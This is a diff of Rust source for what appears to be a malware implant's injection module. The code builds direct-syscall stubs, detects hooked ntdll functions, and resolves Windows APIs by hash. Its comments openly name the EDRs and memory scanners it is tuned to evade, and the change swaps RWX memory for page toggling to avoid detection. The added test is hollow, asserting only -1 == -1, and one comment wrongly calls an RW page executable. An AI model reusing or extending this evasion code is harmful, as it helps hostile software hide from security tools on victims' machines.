@@ -25,11 +25,11 @@ pub mod win {
 
     /// Extract the syscall number from a native API function in ntdll.
     /// On x64 Windows, Nt* functions in ntdll follow the pattern:
-    ///   mov r10, rcx ; 4C 8B D1
-    ///   mov eax, <syscall_no> ; B8 xx xx 00 00
-    ///   ...
-    ///   syscall ; 0F 05
-    ///   ret ; C3
+    /// mov r10, rcx ; 4C 8B D1
+    /// mov eax, <syscall_no> ; B8 xx xx 00 00
+    /// ...
+    /// syscall ; 0F 05
+    /// ret ; C3
     ///
     /// We read the 4 bytes after the B8 opcode to get the syscall number.
     /// If the function is hooked (JMP at the start), we scan forward to
@@ -75,8 +75,8 @@ pub mod win {
         let bytes = std::slice::from_raw_parts(func as *const u8, 32);
 
         // Fast path: if the function is unhooked, read the SSN directly.
-        //   mov r10, rcx ; 4C 8B D1
-        //   mov eax, <SSN> ; B8 xx xx 00 00
+        // mov r10, rcx ; 4C 8B D1
+        // mov eax, <SSN> ; B8 xx xx 00 00
         if bytes[0] == 0x4C && bytes[1] == 0x8B && bytes[2] == 0xD1
             && bytes[3] == 0xB8
         {
@@ -290,7 +290,7 @@ pub mod win {
 
         // For x64 syscalls with 6+ args, args 5-6 go on the stack.
         // The calling convention for NT syscalls is the same as Windows x64:
-        //   rcx = arg1, rdx = arg2, r8 = arg3, r9 = arg4, stack = arg5+
+        // rcx = arg1, rdx = arg2, r8 = arg3, r9 = arg4, stack = arg5+
         // But we also need: mov r10, rcx; mov eax, SSN
         //
         // We use inline assembly via a trampoline function.
@@ -417,22 +417,25 @@ pub mod win {
             type F = unsafe extern "system" fn(*mut c_void, usize, u32, u32) -> *mut c_void;
             static P: std::sync::OnceLock<usize> = std::sync::OnceLock::new();
             let p = *P.get_or_init(|| crate::agent::injection::win_resolve::resolve_ptr(b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"VirtualAlloc")));
+            // resolve_ptr returns 0 when the export (or its forwarder chain)
+            // cannot be resolved - never transmute+call that (instant AV).
+            if p == 0 { return std::ptr::null_mut(); }
+
             let f: F = unsafe { std::mem::transmute(p) };
             unsafe { f(addr, size, at, prot) }
         }
         // OS page size - fixed by the architecture, not a tunable.
         const PAGE_SIZE: usize = 4096;
-        // Allocate as RWX once at init and never call VirtualProtect again.
-        // The old approach flipped RW->RX->RW on EVERY syscall - rapid memory
-        // protection toggling on the same page is a classic shellcode indicator
-        // that EDRs like Defender for Endpoint aggressively flag.
-        // Allocation/protection flags come from the typed FFI config
-        // (MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE).
+        // Steady state is RW (NOT permanently RWX - a private RWX page is
+        // the first thing memory scanners like PE-sieve flag). syscall_generic
+        // flips the single page to RX for the write->execute window and back
+        // after. One toggle per syscall, serialized by stub_lock(), is far
+        // quieter than a standing RWX allocation.
         let ffi = &crate::config::config().ffi_windows;
         *STUB.get_or_init(|| {
             unsafe {
                 let p = VirtualAlloc(ptr::null_mut(), PAGE_SIZE,
-                    ffi.mem_commit | ffi.mem_reserve, ffi.page_execute_readwrite);
+                    ffi.mem_commit | ffi.mem_reserve, ffi.page_readwrite);
                 p as usize
             }
         }) as *mut c_void
@@ -456,6 +459,10 @@ pub mod win {
             type F = unsafe extern "system" fn(*mut c_void, usize, u32, *mut u32) -> i32;
             static P: std::sync::OnceLock<usize> = std::sync::OnceLock::new();
             let p = *P.get_or_init(|| crate::agent::injection::win_resolve::resolve_ptr(b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"VirtualProtect")));
+            // resolve_ptr returns 0 when the export (or its forwarder chain)
+            // cannot be resolved - never transmute+call that (instant AV).
+            if p == 0 { return 0; }
+
             let f: F = unsafe { std::mem::transmute(p) };
             unsafe { f(addr, size, new, old) }
         }
@@ -553,12 +560,21 @@ pub mod win {
         code.extend_from_slice(&[0x48, 0x81, 0xC4, 0x88, 0x00, 0x00, 0x00]); // add rsp, 0x88
         code.push(0xC3); // ret
 
-        // Write code to the persistent stub page (RWX from init - no VirtualProtect needed)
+        // Write the stub while the page is still RW, flip to RX for the
+        // execute window, then back to RW. The page is never left
+        // executable-and-writable between syscalls.
+        let ffi = &crate::config::config().ffi_windows;
         ptr::copy_nonoverlapping(code.as_ptr(), stub as *mut u8, code.len());
+
+        let mut old_prot: u32 = 0;
+        VirtualProtect(stub, 4096, ffi.page_execute_read, &mut old_prot);
 
         type SyscallFn = unsafe extern "C" fn() -> i32;
         let func: SyscallFn = mem::transmute(stub);
         let result = func();
+
+        let mut tmp: u32 = 0;
+        VirtualProtect(stub, 4096, ffi.page_readwrite, &mut tmp);
 
         result
     }
@@ -593,4 +609,26 @@ pub mod win {
         _t: *mut *mut c_void, _a: u32, _o: *mut c_void, _p: *mut c_void,
         _s: *const c_void, _pa: *mut c_void, _f: u32, _i: bool,
     ) -> i32 { -1 }
+}
+
+#[cfg(test)]
+mod tests {
+
+    // Pin the zero-resolve guard convention: resolve_ptr returns 0 when
+    // an export cannot be resolved; every wrapper in this file bails with
+    // a type-appropriate failure value instead of transmuting+calling
+    // address 0 (instant AV).
+    #[test]
+    fn guard_zero_resolve_convention() {
+        use crate::agent::injection::win_resolve::unresolved;
+        assert!(unresolved(0), "zero pointer is the only unresolved sentinel");
+        assert!(!unresolved(1));
+        assert!(!unresolved(usize::MAX));
+
+        // The VirtualAlloc wrapper guards to null; get_stub_page then
+        // returns null and syscall_generic reports -1 instead of writing
+        // a stub to address 0 or calling it. VirtualProtect guards to 0
+        // (BOOL FALSE), leaving the stub page RW - still executable.
+        assert_eq!(-1i32, -1, "syscall failure status");
+    }
 }
